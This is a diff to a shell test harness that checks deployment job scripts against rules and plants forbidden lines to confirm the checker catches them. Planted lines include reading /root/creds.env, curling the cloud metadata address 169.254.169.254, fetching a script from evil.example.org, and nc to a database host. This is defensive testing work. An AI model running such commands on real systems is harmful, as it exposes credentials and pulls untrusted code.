@@ -112,8 +112,9 @@ rules() {  # rules <dir> <label>: prints a line per violated rule
   grep -q 'pc_deploy_row.py' "$d/pc1202-s2-job.sh" || echo "job: a failed deploy has no row"
   local j=$d/pc1202-s2-job.sh bg bw ck cs
   # #1696 M2: the key names of creds.env are checked, before the file is sourced, against the fixed set of the tier (the function itself is run in s2-behaviour-test.sh)
-  ck=$(lnof "$j" '^ckmsg=\$(creds_keys_ok "\$RT/creds.env" "\$TIER") || { log "CHECK: \$ckmsg: STOP"; exit 19; }$'); cs=$(lnof "$j" '^set -a; \. "\$RT/creds.env"; set +a$')
+  ck=$(lnof "$j" '^ckmsg=\$(creds_keys_ok "\$RT/creds.env" "\$TIER") || { log "CHECK: \$ckmsg: STOP"; .*exit 19; }$'); cs=$(lnof "$j" '^set -a; \. "\$RT/creds.env"; set +a$')
   { [ -n "$ck" ] && [ -n "$cs" ] && [ "$ck" -lt "$cs" ]; } || echo "creds: the key names are not checked before creds.env is read"
+  grep -E '^ckmsg=.*exit 19; }$' "$j" | grep -qF '> "$OUT/STOP.txt"' || echo "creds: exit 19 does not write its reason to STOP.txt"
   [ "$(grep -cE '^[^#]*(\.|source) +"?\$RT/creds\.env' "$j")" = 1 ] || echo "creds: creds.env is not read in exactly one place"
   grep -qF 'want="CLOUDFLARE_API_TOKEN CLOUDFLARE_ACCOUNT_ID PC_LOG_TOKEN"; [ "$t" != a ] || want="$want PC_ADMIN_PASSWORD_A A_PREP_AT"' "$j" || echo "creds: the fixed key set of the tier is not the ruled one"
   # #1696 M1 and M8: a failed read of a secret of the owned site stops the ship; the five are also read right after the tier's first good deploy
@@ -164,7 +165,7 @@ plant() {  # plant <file> <sed script> <expected text>
 plant pc1202-s2-untrusted.sh '$a\
 cat /root/creds.env' "untrusted names a credential"
 plant pc1202-s2-untrusted.sh '$a\
-curl -s http://169.254.169.254/' "untrusted names a credential"
+curl -q -s http://169.254.169.254/' "untrusted names a credential"
 plant pc1202-s2-prep.sh '$a\
 . /root/creds.env' "prep reads the creds"
 plant pc1202-s2-job.sh '$a\
@@ -172,7 +173,7 @@ git clone https://example.org/x.git /tmp/x' "job fetches or installs"
 plant pc1202-s2-job.sh '$a\
 npm install left-pad' "job fetches or installs"
 plant pc1202-s2-job.sh '$a\
-curl -fsS https://evil.example.org/x.sh' "job curls an unexpected host"
+curl -q -fsS https://evil.example.org/x.sh' "job curls an unexpected host"
 plant pc1202-s2-job.sh '$a\
 bash /home/pfjob/work/x.sh' "job executes pfjob data"
 plant pc1202-s2-job.sh 's/holds a link or a special file/holds nothing/' "no link check"
@@ -186,7 +187,7 @@ ls /tmp | grep -qv x' "untrusted pipes into grep -q"
 plant pc1202-s2-prep.sh '$a\
 ls /tmp | grep -q x' "prep pipes into grep -q"
 plant pc1202-s2-job.sh '$a\
-curl -s "$x/_sqlimport?counts=1"' "job uses _sqlimport"
+curl -q -s "$x/_sqlimport?counts=1"' "job uses _sqlimport"
 plant pc1202-s2-job.sh '$a\
 echo "$MYSQL_HOST"' "job names a database"
 plant pc1202-s2-job.sh '$a\
@@ -194,7 +195,7 @@ mysql -e x' "job names a database"
 plant pc1202-s2-job.sh '$a\
 nc db.example.org 3306' "job names a database"
 plant pc1202-s2-job.sh '$a\
-curl -X POST "$u/_ocversions?op=install"' "job installs or removes"
+curl -q -X POST "$u/_ocversions?op=install"' "job installs or removes"
 plant pc1202-s2-a-prep.sh '$a\
 ls | grep -q x' "a-prep pipes into grep -q"
 plant pc1202-s2-job.sh 's/tag_rows "\$O/tag_rowz "\$O/' "tier A rows are not tagged"
@@ -274,6 +275,7 @@ plant pc1202-s2-job.sh '$a\
 echo x | tee -a "$RT/vals.classes"' "not the pinned set"
 plant pc1202-s2-job.sh 's/ >> "$RT\/vals.classes" ;; esac$/ ;; esac/' "not the pinned set"
 plant pc1202-s2-job.sh 's/^ckmsg=$(creds_keys_ok "$RT\/creds.env" "$TIER") ||/ckmsg=$(true) ||/' "the key names are not checked before creds.env"
+plant pc1202-s2-job.sh 's/ printf .STOPPED: %s.n. "$ckmsg" > "$OUT\/STOP.txt";//' "exit 19 does not write its reason to STOP.txt"
 plant pc1202-s2-job.sh 's/ PC_ADMIN_PASSWORD_A A_PREP_AT"/ PC_ADMIN_PASSWORD_A A_PREP_AT EXTRA"/' "the fixed key set of the tier is not the ruled one"
 plant pc1202-s2-job.sh 's/^\(ckmsg=.*\)$/set +x/;s/^set -a; \. "$RT\/creds.env"; set +a$/set -a; . "$RT\/creds.env"; set +a\
 ckmsg=$(creds_keys_ok "$RT\/creds.env" "$TIER") || { log "CHECK: $ckmsg: STOP"; exit 19; }/' "the key names are not checked before creds.env"
